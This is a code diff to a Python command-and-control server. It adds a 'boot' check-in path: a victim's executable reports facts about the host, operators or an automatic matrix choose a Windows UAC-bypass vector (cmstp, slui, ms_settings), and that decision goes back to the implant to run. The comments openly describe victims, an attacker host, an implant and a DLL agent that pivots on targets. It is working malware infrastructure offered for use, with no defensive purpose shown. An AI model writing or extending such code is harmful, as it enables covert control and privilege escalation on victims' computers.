@@ -40,6 +40,79 @@ logging.basicConfig(
 )
 log = logging.getLogger("c2_server")
 
+# ── BOOT: victim one-double-click check-ins ───────────────────────────
+# A victim-side exe authenticates with role="boot" and its collected facts
+# IN THE AUTH FRAME. The server (attacker host) decides the UAC vector:
+# operators get a victim_checkin event and may answer within
+# BOOT_DECIDE_WINDOW seconds via the boot module's "decide" action; if
+# nobody answers, the SAME attacker-host matrix (agent/uac_vector_matrix.py
+# — pure data, no implant logic) auto-decides. The decision travels back on
+# the boot socket; the exe just executes whatever the attacker side chose.
+import itertools
+import importlib.util
+
+_BOOT_LOCK = threading.Lock()
+_BOOT_PENDING: dict[int, dict] = {}     # victim_id -> {event, operator, facts, auto}
+_BOOT_SEQ = itertools.count(1)
+BOOT_DECIDE_WINDOW = float(os.environ.get("BOOT_DECIDE_WINDOW", "20"))
+
+
+def _load_matrix():
+    """Operator-side brain, reused server-side for the auto fallback — the
+    implant NEVER decides. Loaded by path so server.py keeps its cwd rules."""
+    path = Path(__file__).resolve().parent.parent / "agent" / "uac_vector_matrix.py"
+    try:
+        spec = importlib.util.spec_from_file_location("uac_vector_matrix", str(path))
+        if spec is None or spec.loader is None:
+            raise RuntimeError("cannot import agent/uac_vector_matrix.py")
+        mod = importlib.util.module_from_spec(spec)
+        spec.loader.exec_module(mod)
+        log.info("Boot vector matrix loaded from %s", path.name)
+        return mod
+    except Exception as exc:                       # pragma: no cover
+        log.warning("Boot matrix unavailable: %s", exc)
+        return None
+
+
+_UVM = _load_matrix()
+
+
+class BootModule:
+    """Server-side module for the operator's answer to a check-in.
+    Actions: decide {victim_id, vector}, pending {}."""
+    name = "boot"
+
+    def handle(self, p: dict) -> dict:
+        action = p.get("action")
+        if action == "decide":
+            try:
+                vid = int(p.get("victim_id", -1))
+            except (TypeError, ValueError):
+                return {"status": "error", "message": "victim_id (int) required"}
+            vec = str(p.get("vector", ""))
+            if vec not in ("cmstp", "slui", "ms_settings", "direct", "none", "auto"):
+                return {"status": "error",
+                        "message": f"vector must be cmstp|slui|ms_settings|direct|none|auto, got {vec!r}"}
+            with _BOOT_LOCK:
+                ent = _BOOT_PENDING.get(vid)
+                if ent is None:
+                    return {"status": "error",
+                            "message": f"no pending check-in for victim_id {vid} "
+                                       "(window already closed?)"}
+                ent["operator"] = vec
+            ent["event"].set()
+            log.info("Operator decision: victim %s -> %s", vid, vec)
+            return {"status": "ok",
+                    "message": f"decision {vec!r} queued for victim {vid}"}
+        if action == "pending":
+            with _BOOT_LOCK:
+                rows = [{"victim_id": vid, "auto_vector": e.get("auto"),
+                         "peer": e.get("peer"), "decided_operator": e.get("operator")}
+                        for vid, e in _BOOT_PENDING.items()]
+            return {"status": "ok", "pending": rows}
+        return {"status": "error", "message": f"boot: unknown action {action!r}"}
+
+
 # ── Module registry (server-side Python implementations) ──────────────
 # All four can answer locally, but dispatch PREFERS the live DLL agent on
 # the victim (dll.cpp implements registry/activity/pivot/... under the same
@@ -52,6 +125,7 @@ MODULES: dict[str, Any] = {
     "rdp":      RDPModule(),
     "registry": RegistryModule(),
     "activity": ActivityModule(),
+    "boot":     BootModule(),     # operator answers to victim check-ins (always server-side)
 }
 
 # ── Auth token ────────────────────────────────────────────────────────
@@ -157,7 +231,8 @@ class ClientHandler(threading.Thread):
         if self.role == "operator":
             with _operators_lock:
                 _operators.add(self)
-        else:
+        elif self.role == "agent":
+            # "boot" check-ins register in neither pool: they are one-shot.
             with _agents_lock:
                 _agents.add(self)
 
@@ -192,6 +267,50 @@ class ClientHandler(threading.Thread):
                 self._pending_resp = None
 
     # ------------------------------------------------------------------
+    def _boot_checkin(self, msg: dict):
+        """A victim double-clicked the collector exe. Score its facts with
+        the attacker-host matrix, ask the humans (20 s window), and send the
+        chosen vector back — the exe executes exactly our decision."""
+        facts = msg.get("facts") if isinstance(msg.get("facts"), dict) else {}
+        auto, regime = "none", "matrix_unavailable"
+        if _UVM is not None:
+            try:
+                res   = _UVM.assess(facts)
+                regime = str(res.get("regime", "?"))
+                v      = res.get("verdict")
+                auto   = str(v["vector"]) if v else "none"
+            except Exception as exc:
+                log.warning("boot matrix assess failed: %s", exc)
+                auto, regime = "none", "matrix_error"
+        with _BOOT_LOCK:
+            vid = next(_BOOT_SEQ)
+            entry = {"event": threading.Event(), "operator": None,
+                     "facts": facts, "auto": auto,
+                     "peer": f"{self.addr[0]}:{self.addr[1]}"}
+            _BOOT_PENDING[vid] = entry
+        self._broadcast_to_operators({
+            "event": "victim_checkin", "victim_id": vid,
+            "peer": entry["peer"], "regime": regime, "auto_vector": auto,
+            "window_s": BOOT_DECIDE_WINDOW, "facts": facts,
+            "message": f"Victim check-in #{vid} from {entry['peer']} "
+                       f"(regime {regime}, auto {auto}) — decide within "
+                       f"{BOOT_DECIDE_WINDOW:.0f}s or the matrix decides",
+        })
+        peer, window = self.addr, BOOT_DECIDE_WINDOW
+        log.info("Victim check-in #%s from %s:%s auto=%s (window %.0fs)",
+                 vid, *peer, auto, window)
+        answered = entry["event"].wait(window)
+        with _BOOT_LOCK:
+            _BOOT_PENDING.pop(vid, None)
+        op = entry["operator"]
+        if answered and op not in (None, "auto"):
+            vector, source = op, "operator"
+        else:
+            vector, source = auto, "matrix_auto"
+        self._send({"status": "ok", "vector": vector, "source": source,
+                    "victim_id": vid})
+
+    # ------------------------------------------------------------------
     def _handle_line(self, raw: bytes):
         try:
             msg = json.loads(raw.decode("utf-8"))
@@ -208,6 +327,11 @@ class ClientHandler(threading.Thread):
                 return
             self.role   = msg.get("role", "operator")
             self.authed = True
+            if self.role == "boot":
+                # One-double-click victim flow: facts rode in on the auth
+                # frame; the SINGLE reply this socket gets is the decision.
+                self._boot_checkin(msg)
+                return
             self._register()
             if self.role == "agent":
                 # Tell every operator a target just arrived — closes the
@@ -270,6 +394,11 @@ class ClientHandler(threading.Thread):
                 log.info("Dispatch module=%r action=%r (server-side, requested) by %s:%s",
                          module_name, payload.get("action"), *self.addr)
                 result = _run_local()
+        elif module_name == "boot":
+            # Boot decisions are ATTACKER-side by design — never relayed.
+            log.info("Dispatch module='boot' action=%r (server-side decision "
+                     "plane) by %s:%s", payload.get("action"), *self.addr)
+            result = _run_local()
         elif agent_connected():
             # Default: the target answers. Victim data beats host data.
             log.info("Relay module=%r action=%r → agent",
